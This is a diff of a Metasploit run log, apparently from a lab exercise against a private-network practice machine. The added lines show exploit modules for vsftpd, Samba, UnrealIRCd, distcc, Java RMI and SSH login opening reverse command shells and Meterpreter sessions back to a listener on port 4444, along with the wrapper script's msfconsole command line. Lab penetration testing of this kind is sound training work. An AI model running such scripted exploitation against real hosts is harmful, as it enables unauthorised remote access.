@@ -1,12 +1,41 @@
 Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
-rc=124
+rc=0
 === 2.ssh_login ===
 msf_rc=0 (ssh_login)
-[*] SSH session 1 opened (192.168.175.131:42589 -> 192.168.175.135:22) at 2026-12-25 23:52:01 -0500
+[*] SSH session 1 opened (192.168.175.131:34009 -> 192.168.175.135:22) at 2026-12-26 02:18:11 -0500
 [*] Auxiliary module execution completed
 
 === 2.vsftpd ===
 msf_rc=0 (vsftpd)
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:38713) at 2026-12-25 23:52:20 -0500
+[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58844) at 2026-12-26 02:18:26 -0500
 
 === 2.samba ===
+/tmp/part2-modules.sh: line 96:  2297 Done                       echo kali
+      2298 Killed                     | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
+msf_rc=137 (samba)
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58845) at 2026-12-26 02:18:44 -0500
+
+=== 2.unreal ===
+/tmp/part2-modules.sh: line 96:  2350 Done                       echo kali
+      2351 Killed                     | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
+msf_rc=137 (unreal)
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:54693) at 2026-12-26 02:21:15 -0500
+
+=== 2.distcc ===
+/tmp/part2-modules.sh: line 96:  2400 Done                       echo kali
+      2401 Killed                     | sudo -S timeout -k 15 120 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
+msf_rc=137 (distcc)
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:54695) at 2026-12-26 02:23:14 -0500
+
+=== 2.java_rmi ===
+msf_rc=0 (java_rmi)
+[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:43608) at 2026-12-26 02:25:23 -0500
+
+=== all sessions across the six consoles ===
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:54695) at 2026-12-26 02:23:14 -0500
+[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:43608) at 2026-12-26 02:25:23 -0500
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58845) at 2026-12-26 02:18:44 -0500
+[*] SSH session 1 opened (192.168.175.131:34009 -> 192.168.175.135:22) at 2026-12-26 02:18:11 -0500
+[*] Command shell session 1 opened (192.168.175.131:4444 -> 192.168.175.135:54693) at 2026-12-26 02:21:15 -0500
+[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58844) at 2026-12-26 02:18:26 -0500
+=== END PART 2 ===
